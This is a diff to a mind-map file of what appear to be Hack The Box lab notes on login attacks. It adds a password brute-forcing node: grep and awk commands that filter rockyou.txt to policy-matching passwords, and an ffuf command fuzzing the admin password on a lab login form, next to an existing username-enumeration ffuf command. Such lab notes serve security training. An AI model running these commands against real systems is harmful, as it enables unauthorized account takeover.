@@ -1579,6 +1579,11 @@
 <node TEXT="Brute-Forcing Usernames" ID="ID_702906998" CREATED="1798536145960" MODIFIED="1798536152098">
 <node TEXT="ffuf -w /usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames.txt -u http://154.57.164.70:33083/index.php -X POST -H &quot;Content-Type: application/x-www-form-urlencoded&quot; -d &quot;username=FUZZ&amp;password=invalid&quot; -fr &quot;Unknown user&quot;" ID="ID_1131026429" CREATED="1798536153054" MODIFIED="1798536174906"/>
 </node>
+<node TEXT="Brute-Forcing Passwords" ID="ID_1592466850" CREATED="1798595951398" MODIFIED="1798595953687">
+<node TEXT="starkiller9000000@htb[/htb]$ grep &apos;[[:upper:]]&apos; /opt/useful/seclists/Passwords/Leaked-Databases/rockyou.txt | grep &apos;[[:lower:]]&apos; | grep &apos;[[:digit:]]&apos; | grep -E &apos;.{10}&apos; &gt; custom_wordlist.txt&#xa;&#xa;starkiller9000000@htb[/htb]$ wc -l custom_wordlist.txt" ID="ID_153313540" CREATED="1798595969910" MODIFIED="1798595970949"/>
+<node TEXT="awk &apos;length($0) &gt;= 10 &amp;&amp; /[a-z]/ &amp;&amp; /[A-Z]/ &amp;&amp; /[0-9]/&apos; /opt/useful/seclists/Passwords/Leaked-Databases/rockyou.txt &gt; custom_wordlist.txt" ID="ID_1826331665" CREATED="1798595996283" MODIFIED="1798595997181"/>
+<node TEXT="ffuf -w ./custom_wordlist.txt -u http://172.17.0.2/index.php -X POST -H &quot;Content-Type: application/x-www-form-urlencoded&quot; -d &quot;username=admin&amp;password=FUZZ&quot; -fr &quot;Invalid username&quot;" ID="ID_1555303195" CREATED="1798596026698" MODIFIED="1798596027408"/>
+</node>
 </node>
 </node>
 </map>
